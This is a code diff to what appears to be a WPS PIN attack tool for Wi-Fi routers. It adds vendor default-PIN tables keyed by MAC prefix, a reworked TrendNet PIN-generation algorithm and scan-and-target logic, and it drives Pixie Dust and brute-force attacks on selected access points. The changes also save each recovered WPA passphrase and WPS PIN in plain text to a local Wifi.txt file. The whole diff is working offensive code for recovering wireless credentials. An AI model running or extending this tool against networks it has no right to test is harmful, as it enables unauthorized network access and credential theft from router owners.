@@ -381,8 +381,8 @@ class WPSpin:
             # Asus devices
             'pinAsusDSLN10': {'name': 'ASUS DSL-N10', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 77898951},
 
-            # Edimax devices
-            'pinEdimax': {'name': 'Edimax', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 26713366},
+            # Edimax devices (extended static)
+            'pinEdimax2': {'name': 'Edimax v2', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 26713366},
 
             # Sapido devices
             'pinSapidoRB1602': {'name': 'Sapido RB-1602', 'mode': self.ALGO_STATIC, 'gen': lambda mac: 79679190},
@@ -609,7 +609,8 @@ class WPSpin:
             'pinUR814AC': ('D4BF7F60',),
             'pinUR825AC': ('D4BF7F5',),
             'pinOnlime': ('D4BF7F', 'F8C091', '144D67', '784476', '0014D1'),
-            'pinEdimax': ('801F02', '00E04C'),
+            'pinEdimax':  ('801F02', '00E04C'),
+            'pinEdimax2': ('801F02', '00E04C'),
             'pinThomson': ('002624', '4432C8', '88F7C7', 'CC03FA'),
             'pinHG532x': ('00664B', '086361', '087A4C', '0C96BF', '14B968', '2008ED', '2469A5', '346BD3', '786A89', '88E3AB', '9CC172', 'ACE215', 'D07AB5', 'CCA223', 'E8CD2D', 'F80113', 'F83DFF'),
             'pinH108L': ('4C09B4', '4CAC0A', '84742A4', '9CD24B', 'B075D5', 'C864C7', 'DC028E', 'FCC897'),
@@ -682,17 +683,18 @@ class WPSpin:
         + (((b[0] + b[1]) % 10) * 1000000)
         return pin
 
-    def pinTrendNet(self, bssid):
-        """TrendNet WPS PIN algorithm based on last 3 MAC bytes."""
+    def pinTrendNet(self, mac):
+        """TrendNet WPS PIN — NIC byte-reversal XOR algorithm."""
         try:
-            last_3 = bssid.string.replace(':', '')[-6:]
-            merge = last_3[4:] + last_3[2:4] + last_3[:2]
-            string = int(merge, 16) % 10000000
-            pin = 10 * string
-            pin_with_checksum = pin + self.checksum(pin)
-            return f"{pin_with_checksum:08d}"
-        except ValueError:
-            return "12345670"
+            nic = mac.integer & 0xFFFFFF
+            b0 = (nic >> 16) & 0xFF
+            b1 = (nic >> 8) & 0xFF
+            b2 = nic & 0xFF
+            merged = (b2 << 16) | (b1 << 8) | b0
+            pin_val = merged % 10000000
+            return pin_val
+        except Exception:
+            return 0
 
     def pinEasybox(self, bssid):
         """EasyBox (Arcadyan) WPS PIN algorithm."""
@@ -1267,16 +1269,23 @@ class Companion:
         return False
 
     def __credentialPrint(self, wps_pin=None, wpa_psk=None, essid=None):
-        print(f"\n{green}{'='*50}{reset}")
-        print(f"{ok} {cyan}WPS PIN:{reset} {white}{wps_pin}{reset}")
-        print(f"{ok} {cyan}WPA PSK:{reset} {white}{wpa_psk}{reset}")
-        print(f"{ok} {cyan}AP SSID:{reset} {white}{essid}{reset}")
-        print(f"{green}{'='*50}{reset}\n")
-        save_entry(
-            ssid=essid,
-            pin=wps_pin,
-            psk=wpa_psk
-        )
+        print(f"\n{green}{'═'*60}{reset}")
+        print(f"{ok} {cyan}WPS PIN  :{reset} {white}{wps_pin}{reset}")
+        print(f"{ok} {cyan}WPA PSK  :{reset} {white}{wpa_psk}{reset}")
+        print(f"{ok} {cyan}AP SSID  :{reset} {white}{essid}{reset}")
+        print(f"{green}{'═'*60}{reset}\n")
+        save_entry(ssid=essid, pin=wps_pin, psk=wpa_psk)
+        try:
+            wifi_txt = os.path.join(os.path.dirname(os.path.realpath(__file__)), 'Wifi.txt')
+            with open(wifi_txt, 'a', encoding='utf-8') as f:
+                f.write('=' * 50 + '\n')
+                f.write(f' Wifi Name     : {essid}\n')
+                f.write(f' Wifi Password : {wpa_psk}\n')
+                f.write(f' Wifi WPS PIN  : {wps_pin}\n')
+                f.write('=' * 50 + '\n')
+            print(f"{ok} Credentials also saved to: {wifi_txt}")
+        except Exception:
+            pass
 
     def __saveResult(self, bssid, essid, wps_pin, wpa_psk):
         if not os.path.exists(self.reports_dir):
@@ -1585,7 +1594,8 @@ class WiFiScanner:
                         'Model': '',
                         'Model number': '',
                         'Device name': '',
-                        'ESSID': ''
+                        'ESSID': '',
+                        'Level': -100
                      }
                 )
             networks[-1]['BSSID'] = result.group(1).upper()
@@ -1749,7 +1759,13 @@ class WiFiScanner:
         networks = self.iw_scanner()
         if not networks:
             print(f'{err} No WPS networks found.')
-            return
+            print(f'{info} Tips: enable hotspot, toggle WiFi off, check location is on.')
+            for i in range(4, -1, -1):
+                sys.stdout.write(f'\r{info} Auto-restarting scan in [{i + 1}] second(s)…  ')
+                sys.stdout.flush()
+                time.sleep(1)
+            print()
+            return self.prompt_network()
         while 1:
             try:
                 networkNo = input(f'{ask} Select target (press Enter to refresh): ')
@@ -1931,18 +1947,19 @@ if __name__ == '__main__':
         die('Unable to up interface "{}"'.format(args.interface))
 
     while True:
+        android_network = AndroidNetwork()
         try:
-            android_network = AndroidNetwork()
-
             if isAndroid() is True:
                 android_network.storeAlwaysScanState()
                 android_network.disableWifi()
 
-
-            companion = Companion(args.interface, args.write, print_debug=args.verbose)
             if args.pbc:
+                # PBC mode: no scan needed — start Companion and push button connect
+                companion = Companion(args.interface, args.write, print_debug=args.verbose)
                 companion.single_connection(pbc_mode=True)
             else:
+                # Resolve BSSID via scan BEFORE starting wpa_supplicant (Companion)
+                # so that iw scan can run on the interface without conflict.
                 if not args.bssid:
                     try:
                         with open(args.vuln_list, 'r', encoding='utf-8') as file:
@@ -1956,15 +1973,29 @@ if __name__ == '__main__':
                     if network_info:
                         args.bssid = network_info[0]
                         args.ssid = network_info[1] if len(network_info) > 1 else None
+                    else:
+                        # No network selected / scan found nothing
+                        if not args.loop:
+                            break
+                        else:
+                            args.bssid = None
+                            continue
 
                 if args.bssid:
+                    # Companion (wpa_supplicant) starts here, AFTER we have the target BSSID
                     companion = Companion(args.interface, args.write, print_debug=args.verbose)
                     if args.bruteforce:
                         companion.smart_bruteforce(args.bssid, args.pin, args.delay)
                     else:
-                        companion.single_connection(bssid=args.bssid, ssid=getattr(args, 'ssid', None),
-                                                    pin=args.pin, pixiemode=args.pixie_dust,
-                                                    showpixiecmd=args.show_pixie_cmd, pixieforce=args.pixie_force)
+                        companion.single_connection(
+                            bssid=args.bssid,
+                            ssid=getattr(args, 'ssid', None),
+                            pin=args.pin,
+                            pixiemode=args.pixie_dust,
+                            showpixiecmd=args.show_pixie_cmd,
+                            pixieforce=args.pixie_force
+                        )
+
             if not args.loop:
                 break
             else:
@@ -1972,7 +2003,7 @@ if __name__ == '__main__':
         except KeyboardInterrupt:
             if args.loop:
                 if input(f"\n{ask} Exit the script (otherwise continue to AP scan)? [N/y] ").lower() == 'y':
-                    print(f"{info} Aborting…")
+                    print(f"\n{info} Aborting…")
                     break
                 else:
                     args.bssid = None
